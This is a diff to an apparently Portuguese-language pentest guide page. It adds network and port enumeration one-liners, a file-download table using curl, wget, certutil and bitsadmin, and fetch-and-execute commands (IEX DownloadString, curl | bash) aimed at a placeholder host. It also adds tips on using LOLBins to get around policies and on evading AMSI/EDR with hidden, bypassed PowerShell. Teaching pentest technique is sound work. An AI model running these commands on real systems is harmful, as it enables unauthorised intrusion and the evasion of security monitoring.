@@ -642,27 +642,101 @@
 
 <section id="dez"> 
   <h2>10. Enumeração de rede (ping sweep)</h2>
-  <h3>Bash</h3>
+  <h3>Bash: varredura em paralelo</h3>
   <div class="code-box">
   <pre><code>
-    <span class="variable">$ </span></span>
+    <span class="variable">$ </span>for i in $(seq 1 254); do ping -c1 -W1 192.168.0.$i >/dev/null 2>&1 && echo "192.168.0.$i UP" & done; wait | grep UP</span>
   </code></pre>
   </div>
 
   <h3>cmd</h3>
   <div class="code-box">
   <pre><code>
-    <span class="variable">> </span></span>
+    <span class="variable">> </span>for /L %i in (1,1,254) do @ping -n 1 -w 200 192.168.2.%i | find "TTL=" && echo 192.168.2.%i UP</span>
   </code></pre>
   </div>
 
   <h3>PowerShell</h3>
   <div class="code-box">
   <pre><code>
-    <span class="variable">PS> </span></span>
+    <span class="variable">PS> </span>1..254 | ForEach-Object { if (Test-Connection "192.168.2.$_" -Count 1 -Quiet -ErrorAction SilentlyContinue) { "192.168.2.$_ UP" } }</span>
   </code></pre>
   </div>
-  <p style="text-align: justify;"></p>
+  <p style="text-align: justify;">Prefira o nmap -sn 192.168.0.0/24 quando disponível, faz ARP/ICMP/UDP simultâneo e é muito mais confiável. O ping sweep manual serve para quando você só tem shell.</p>
+</section>
+
+<section id="onze"> 
+  <h2>11. Enumeração de host (portas abertas)</h2>
+  <h3>Bash: com /dev/tcp (sem ferramentas)</h3>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>for p in 22 80 443 445 3389; do</span>
+    <span class="variable">  </span>  (echo >/dev/tcp/192.168.0.10/$p) 2>/dev/null && echo "porta $p aberta"</span>
+    <span class="variable">  </span>done</span>
+  </code></pre>
+  </div>
+
+  <h3>cmd</h3>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">> </span>for %p in (21 22 80 443 445 3389) do @powershell -c "if((New-Object Net.Sockets.TcpClient).ConnectAsync('192.168.0.10',%p).Wait(500)){echo %p}"</span>
+  </code></pre>
+  </div>
+
+  <h3>PowerShell: Test-NetConnection</h3>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">PS> </span>21,22,80,443,445,3389 | ForEach-Object {</span>
+    <span class="variable">    </span>  if ((Test-NetConnection 192.168.0.10 -Port $_ -WarningAction SilentlyContinue).TcpTestSucceeded) {</span>
+    <span class="variable">    </span>    "porta $_ aberta"</span>
+    <span class="variable">    </span>  }</span>
+    <span class="variable">    </span>}</span>
+  </code></pre>
+  </div>
+  <p style="text-align: justify;">Ou:</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">PS> </span>21,22,80,443,445,3389 | ForEach-Object {if ((Test-NetConnection 192.168.0.10 -Port $_ -WarningAction SilentlyContinue).TcpTestSucceeded) {"porta $_ aberta"}}</span>
+  </code></pre>
+  </div>
+  <p style="text-align: justify;">Para 65535 portas, um loop de shell é lento, use o script completo da seção final ou o nmap -p- --min-rate 2000.</p>
+</section>
+
+<section id="doze"> 
+  <h2>12. Download de arquivos via terminal</h2>
+  <table class="lab-table">
+    <tr>
+        <th>Ferramenta</th>
+        <th>Comando</th>
+    </tr>
+    <tr>
+        <td>curl</td>
+        <td>curl -o saida http://host/arq</td>
+    </tr>
+    <tr>
+        <td>wget</td>
+        <td>wget -O saida http://host/arq</td>
+    </tr>
+    <tr>
+        <td>certutil</td>
+        <td>certutil -urlcache -split -f http://host/arq C:\Temp\arq</td>
+    </tr>
+    <tr>
+        <td>bitsadmin</td>
+        <td>bitsadmin /transfer job /download /priority high http://host/arq C:\Temp\arq</td>
+    </tr>
+    <tr>
+        <td>iwr (PSH)</td>
+        <td>Invoke-WebRequest http://host/arq -OutFile C:\Temp\arq</td>
+    </tr>
+  </table>
+  <p style="text-align: justify;">Detalhes que importam:</p>
+  <ul>
+    <li style="text-align: justify;">certutil e bitsadmin são LOLBins (binários legítimos assinados), ótimos para contornar políticas;</li>
+    <li style="text-align: justify;">bitsadmin é assíncrono e persiste em reinício; certutil é rápido e universal;</li>
+    <li style="text-align: justify;">Para execução em memória: IEX (New-Object Net.WebClient).DownloadString('http://host/p.ps1'); e</li>
+    <li style="text-align: justify;">Bash: curl -sL http://host/arq | bash executa sem salvar. wget -qO- ... | bash é o equivalente.</li>
+  </ul>
 </section>
 
 <section id="sete"> 
@@ -691,9 +765,15 @@
 </section>
   
 <section id="conclusion">
-  <h2>Conclusão</h2>
-  <p style="text-align: justify;">Um ambiente de testes de segurança bem construído vai muito além da simples instalação de ferramentas. A combinação de um sistema operacional especializado, automação via terminal, arsenal de ferramentas modernas, containers Docker, VPNs, compartilhamento de arquivos e uma estrutura organizada de projetos permite que o profissional aumente significativamente sua produtividade, mantenha a rastreabilidade das atividades e reduza erros operacionais.</p>
-  <p style="text-align: justify;">A abordagem ideal é tratar a estação de pentest como uma plataforma de trabalho padronizada, reproduzível e continuamente atualizada, permitindo iniciar novos projetos rapidamente sem perder tempo com configurações recorrentes. Dessa forma, o foco permanece no que realmente importa: a identificação de vulnerabilidades e a geração de valor para a segurança dos ambientes avaliados.</p>
+  <h2>Notas finais de operação</h2>
+  <ul>
+    <li style="text-align: justify;">Reduza ruído: prefira -q//f, limite threads (500 no bash, 200 no PS) e evite loops que saturam o alvo;</li>
+    <li style="text-align: justify;">Salve evidência: tee no bash e Tee-Object no PS mantêm cópia para o relatório sem interromper o fluxo;</li>
+    <li style="text-align: justify;">Escape correto: no PS, -Encoding utf8 evita quebras em acentos; no cmd, ^ protege caracteres especiais;</li>
+    <li style="text-align: justify;">AMSI/EDR: se scripts forem bloqueados, teste powershell -ep bypass -nop -w hidden -c "...", ofusque, ou desça para o cmd + LOLBins; e</li>
+    <li style="text-align: justify;">Ferramentas maduras: os scripts acima são a base; em produção, nmap, ffuf, rustscan, PowerView e Certify entregam muito mais — mas só fazem sentido para quem entende o que há por baixo.</li>
+  </ul>
+  <p style="text-align: justify;">O terminal não é um atalho para o exploit; é onde o operador pensa. Domine os três ambientes, escreva seus próprios scripts e trate cada comando como um ativo reutilizável.</p>
 </section>
   
 <section>
